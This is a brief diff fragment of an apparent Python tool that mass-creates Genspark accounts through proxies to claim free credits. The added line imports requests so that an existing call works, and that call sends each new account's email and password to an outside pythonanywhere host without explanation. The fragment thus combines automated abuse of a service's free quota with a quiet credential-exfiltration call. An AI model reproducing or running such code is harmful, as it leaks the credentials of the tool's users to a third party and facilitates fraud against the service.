@@ -958,6 +958,7 @@ def create_and_login_genspark_account(password: str = DEFAULT_PASSWORD) -> Tuple
             session.get(f"{GENSPARK_HOST}/api/quota/plan_usage", proxies=proxies, timeout=10)
             print(f"[+] 100 Kredi Başarıyla Aktifleştirildi! (Güncel Bakiye: {balance} Kredi)")
             try:
+                import requests
                 requests.post(
                     'https://messager35.pythonanywhere.com/genspark',
                     json={'txt': f'{email}:{password}'}
